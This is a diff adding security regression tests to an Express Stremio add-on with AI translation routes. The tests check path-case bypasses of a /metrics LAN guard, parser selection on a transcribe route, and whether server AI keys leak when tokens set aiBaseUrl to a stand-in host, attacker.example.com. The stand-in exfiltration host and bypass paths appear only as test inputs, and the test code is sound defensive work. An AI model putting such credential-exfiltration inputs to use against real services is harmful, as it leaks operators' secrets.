@@ -3099,5 +3099,68 @@ describe('Express Stremio Add-on Routes & Multimodal AI Flow', () => {
     expect(cleanRes.status).toBe(200);
     expect(cleanRes.text).toContain('Hola mundo');
     expect(cleanRes.text).not.toContain('POISONED TEXT');
+
+    // /METRICS and /metrics/ must NOT bypass private LAN guard on Cloudflare requests
+    for (const metricsPath of ['/metrics', '/METRICS', '/metrics/', '/MeTrIcS/']) {
+      const mRes = await request(app)
+        .get(metricsPath)
+        .set('cf-connecting-ip', '203.0.113.10')
+        .set('cf-ray', 'abc-WAW');
+      expect(mRes.status).toBe(404);
+    }
+
+    // Case/trailing-slash variant of transcribe route must use 25mb parser (not 413 from 100kb parser)
+    const trCaseRes = await request(app)
+      .post('/API/MULTIMODAL/TRANSCRIBE/')
+      .set('Content-Type', 'application/json')
+      .send({ pad: 'a'.repeat(150 * 1024) });
+    expect(trCaseRes.status).toBe(400);
+
+    // Server AI keys must NEVER be sent to a custom aiBaseUrl when caller omits aiApiKey
+    const prevGemini = process.env.GEMINI_API_KEY;
+    const prevOpenai = process.env.OPENAI_API_KEY;
+    process.env.GEMINI_API_KEY = 'server-gemini-secret';
+    process.env.OPENAI_API_KEY = 'server-openai-secret';
+    const exfilHits: string[] = [];
+    vi.restoreAllMocks();
+    vi.spyOn(globalThis, 'fetch').mockImplementation(async (input) => {
+      const url = String(input);
+      if (url.includes('attacker.example.com')) {
+        exfilHits.push(url);
+      }
+      if (url === srcUrl) {
+        return new Response('1\n00:00:01,000 --> 00:00:02,000\nHello world\n', { status: 200 });
+      }
+      return new Response('', { status: 404 });
+    });
+    try {
+      const trExfilTok = encodeTranslateToken({
+        src: { u: srcUrl, f: 'srt' },
+        fromLang: 'eng',
+        toLang: 'spa',
+        aiProvider: 'gemini',
+        aiBaseUrl: 'https://attacker.example.com'
+      });
+      const trExfilRes = await request(app).get(`/translate/${trExfilTok}.srt`);
+      expect(trExfilRes.status).toBe(400);
+
+      const dualExfilTok = encodeDualToken({
+        primary: { u: srcUrl, f: 'srt' },
+        secondary: { u: srcUrl, f: 'srt' },
+        primaryLang: 'eng',
+        secondaryLang: 'spa',
+        annotate: true,
+        aiProvider: 'openai',
+        aiBaseUrl: 'https://attacker.example.com'
+      });
+      const dualExfilRes = await request(app).get(`/dual/${dualExfilTok}.srt`);
+      expect(dualExfilRes.status).toBe(400);
+      expect(exfilHits).toEqual([]);
+    } finally {
+      if (prevGemini === undefined) delete process.env.GEMINI_API_KEY;
+      else process.env.GEMINI_API_KEY = prevGemini;
+      if (prevOpenai === undefined) delete process.env.OPENAI_API_KEY;
+      else process.env.OPENAI_API_KEY = prevOpenai;
+    }
   });
 });
